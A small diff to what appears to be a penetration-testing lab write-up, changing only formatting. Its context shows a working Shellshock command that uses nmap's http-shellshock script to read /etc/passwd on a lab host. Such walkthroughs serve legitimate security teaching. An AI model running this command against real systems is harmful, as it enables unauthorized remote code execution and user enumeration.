@@ -17,7 +17,7 @@ Searching Google and using [searchsploit](https://github.com/jfustolojr/SEC-335/
 
 ### 4. Remote Code Execution
 ***
-Taking inspiration from the code from step 1, and using nmap's http script executer, we can read the contents of /etc/passwd to discover users:
+Taking inspiration from the code from step 1, and using nmap's http script executer, we can read the contents of ```/etc/passwd``` to discover users:
 
 ```sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /bin/cat /etc/passwd" 10.0.5.23```
 
